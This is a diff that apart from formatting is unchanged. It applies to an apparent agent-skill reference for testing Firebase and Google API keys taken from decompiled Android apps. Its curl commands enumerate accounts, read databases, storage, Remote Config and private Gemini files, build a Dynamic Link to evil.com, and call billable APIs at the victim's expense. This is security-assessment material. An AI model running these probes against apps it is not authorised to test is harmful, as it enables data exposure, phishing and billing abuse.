@@ -11,7 +11,7 @@ This reference is invoked from Phase 9 of `SKILL.md`, and only after `scripts/fi
 Before running any test, extract these values from the decompiled APK:
 
 | Value | Typical location |
-| ---|---|
+| --- | --- |
 | `API_KEY` | `res/values/strings.xml` → `google_api_key`; `AndroidManifest.xml` → `com.google.android.maps.v2.API_KEY` |
 | `PROJECT_ID` | `res/values/strings.xml` → `project_id` |
 | `DB_URL` | `res/values/strings.xml` → `firebase_database_url` |
@@ -74,6 +74,7 @@ curl -s -X POST "https://identitytoolkit.googleapis.com/v1/accounts:createAuthUr
   -H "Content-Type: application/json" \
   -d '{"identifier":"test@test.com","continueUri":"https://example.com"}' | python3 -m json.tool
 ```
+
 **Look for:** `registered: true/false` (enumeration), `allProviders` (enabled auth methods).
 
 ### 1.5 Google Sign-In Provider
@@ -83,6 +84,7 @@ curl -s -X POST "https://identitytoolkit.googleapis.com/v1/accounts:signInWithId
   -H "Content-Type: application/json" \
   -d '{"postBody":"id_token=test&providerId=google.com","requestUri":"https://example.com","returnSecureToken":true}' | python3 -m json.tool
 ```
+
 **Look for:** `OPERATION_NOT_ALLOWED` (disabled) vs `INVALID_IDP_RESPONSE` (enabled but bad token).
 
 ### 1.6 Apple Sign-In Provider
@@ -94,6 +96,7 @@ curl -s -X POST "https://identitytoolkit.googleapis.com/v1/accounts:signInWithId
 ```
 
 ### 1.7 Phone Auth
+
 ```bash
 curl -s -X POST "https://identitytoolkit.googleapis.com/v1/accounts:sendVerificationCode?key=${API_KEY}" \
   -H "Content-Type: application/json" \
@@ -115,6 +118,7 @@ curl -s -X POST "https://identitytoolkit.googleapis.com/v1/accounts:sendOobCode?
   -H "Content-Type: application/json" \
   -d '{"requestType":"PASSWORD_RESET","email":"admin@target.com"}' | python3 -m json.tool
 ```
+
 **Look for:** `EMAIL_NOT_FOUND` vs success (user exists → enumeration).
 
 ### 1.10 Custom Token Sign-In
@@ -126,6 +130,7 @@ curl -s -X POST "https://identitytoolkit.googleapis.com/v1/accounts:signInWithCu
 ```
 
 ### 1.11 Lookup Account by Token (requires a `$JWT` from 1.1 or 1.2)
+
 ```bash
 curl -s -X POST "https://identitytoolkit.googleapis.com/v1/accounts:lookup?key=${API_KEY}" \
   -H "Content-Type: application/json" \
@@ -153,6 +158,7 @@ done
 ```
 
 ### 2.3 Read Rules
+
 ```bash
 curl -s "${DB_URL}/.settings/rules.json"
 ```
@@ -193,6 +199,7 @@ done
 ```
 
 ### 3.3 Authenticated (requires `$JWT`)
+
 ```bash
 curl -s "https://firestore.googleapis.com/v1/projects/${PROJECT_ID}/databases/(default)/documents" \
   -H "Authorization: Bearer ${JWT}"
@@ -217,6 +224,7 @@ curl -s -X POST "https://firebaseremoteconfig.googleapis.com/v1/projects/${GCM_S
     \"appVersion\": \"1.0.0\"
   }"
 ```
+
 **Look for:** `"state": "UPDATE"` with `entries` containing config values (exposed) vs `"state": "NO_TEMPLATE"` (empty).
 
 ---
@@ -228,6 +236,7 @@ curl -s -X POST "https://firebaseremoteconfig.googleapis.com/v1/projects/${GCM_S
 curl -s "https://firebasestorage.googleapis.com/v0/b/${PROJECT_ID}.appspot.com/o?key=${API_KEY}"
 curl -s "https://firebasestorage.googleapis.com/v0/b/${PROJECT_ID}.firebasestorage.app/o?key=${API_KEY}"
 ```
+
 **Look for:** JSON with `items` array (listing files) vs `403`/`404`.
 
 ---
@@ -241,6 +250,7 @@ curl -s -X POST "https://firebasedynamiclinks.googleapis.com/v1/shortLinks?key=$
     "longDynamicLink": "https://<domain>.page.link/?link=https://evil.com&apn=<package>"
   }'
 ```
+
 **Look for:** URL whitelist validation error (secure) vs short link creation (phishing vector).
 
 ---
@@ -262,21 +272,25 @@ curl -s -X POST "https://fcm.googleapis.com/fcm/send" \
 Reference: <https://trufflesecurity.com/blog/google-api-keys-werent-secrets-but-then-gemini-changed-the-rules>
 
 ### 8.1 List Files (may contain private uploaded data)
+
 ```bash
 curl -s "https://generativelanguage.googleapis.com/v1beta/files?key=${API_KEY}"
 ```
 
 ### 8.2 List Models
+
 ```bash
 curl -s "https://generativelanguage.googleapis.com/v1beta/models?key=${API_KEY}"
 ```
 
 ### 8.3 Cached Contents (may contain private cached prompts/data)
+
 ```bash
 curl -s "https://generativelanguage.googleapis.com/v1beta/cachedContents?key=${API_KEY}"
 ```
 
 ### 8.4 Generate Content (free AI usage at victim's expense)
+
 ```bash
 curl -s -X POST "https://generativelanguage.googleapis.com/v1beta/models/gemini-pro:generateContent?key=${API_KEY}" \
   -H "Content-Type: application/json" \
@@ -291,6 +305,7 @@ curl -s -X POST "https://generativelanguage.googleapis.com/v1beta/models/gemini-
 ## 9. Other Google APIs (Billable)
 
 ### 9.1 Maps Platform (all billable per-request)
+
 ```bash
 curl -s "https://maps.googleapis.com/maps/api/place/textsearch/json?query=test&key=${API_KEY}"
 curl -s "https://maps.googleapis.com/maps/api/place/nearbysearch/json?location=0,0&radius=500&key=${API_KEY}"
@@ -303,6 +318,7 @@ curl -sI "https://maps.googleapis.com/maps/api/staticmap?center=0,0&zoom=5&size=
 ```
 
 ### 9.2 AI/ML APIs
+
 ```bash
 curl -s -X POST "https://vision.googleapis.com/v1/images:annotate?key=${API_KEY}" \
   -H "Content-Type: application/json" -d '{"requests":[]}'
@@ -321,6 +337,7 @@ curl -s -X POST "https://texttospeech.googleapis.com/v1/text:synthesize?key=${AP
 ```
 
 ### 9.3 Other Services
+
 ```bash
 curl -s "https://www.googleapis.com/customsearch/v1?key=${API_KEY}&q=test&cx=000000000000000000000:aaaaaaaaaaa"
 curl -s "https://www.googleapis.com/youtube/v3/search?key=${API_KEY}&part=snippet&q=test&maxResults=1"
@@ -332,7 +349,7 @@ curl -s "https://cloudfunctions.googleapis.com/v1/projects/${PROJECT_ID}/locatio
 ## Interpreting Results
 
 | Response | Meaning |
-|---|---|
+| --- | --- |
 | `SERVICE_DISABLED` (403) | API not enabled on this project — not exploitable |
 | `PERMISSION_DENIED` (403) | API enabled but key restricted or security rules block access |
 | `REQUEST_DENIED` | API not activated for this key specifically |
